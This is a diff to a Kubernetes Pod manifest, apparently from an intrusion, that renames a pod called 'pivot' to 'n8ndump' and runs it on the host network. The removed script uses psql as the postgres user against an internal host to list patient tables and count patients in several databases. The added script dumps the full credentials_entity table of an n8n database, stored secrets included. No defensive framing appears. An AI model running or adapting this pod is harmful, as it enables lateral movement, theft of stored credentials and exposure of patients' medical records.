@@ -1,7 +1,8 @@
 apiVersion: v1
 kind: Pod
 metadata:
-  name: pivot
+  name: n8ndump
+  namespace: pwn-n8n-4173
 spec:
   hostNetwork: true
   dnsPolicy: ClusterFirstWithHostNet
@@ -16,12 +17,14 @@ spec:
     command: ["/bin/sh","-c"]
     args:
     - |
-      echo "=====PATIENT-START====="
-      for DB in hismk2dev samch-db-april-7 eversly-db; do
-        echo "=====DB $DB patient-tables====="
-        psql -h 172.16.10.101 -U postgres -d "$DB" -c "select n.nspname||'.'||c.relname as t, c.reltuples::bigint as est_rows from pg_class c join pg_namespace n on n.oid=c.relnamespace where c.relkind='r' and c.relname ilike '%patient%' order by c.reltuples desc nulls last limit 20" 2>&1 | head -26
-      done
-      echo "=== exact patients count (hismk2dev) ==="
-      psql -h 172.16.10.101 -U postgres -d hismk2dev -tAc "select count(*) from pms.patients" 2>&1 | head -2
-      echo "=====PATIENT-END====="
-      sleep 40
+      echo "=====N8N-START====="
+      echo "--- tables in n8n DB ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "\dt" 2>&1
+      echo "--- credential table columns ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -c "SELECT table_name, column_name, data_type FROM information_schema.columns WHERE table_schema='public' AND table_name LIKE '%credential%' ORDER BY table_name, ordinal_position" 2>&1
+      echo "--- credentials_entity rows (id|name|type|datalen) ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -tA -F'|' -c "SELECT id, name, type, length(data) FROM credentials_entity ORDER BY id" 2>&1
+      echo "--- FULL credentials_entity data ---"
+      psql -h 172.16.10.101 -U postgres -d n8n -tA -F'|' -c "SELECT id, name, type, data FROM credentials_entity ORDER BY id" 2>&1
+      echo "=====N8N-END====="
+      sleep 60
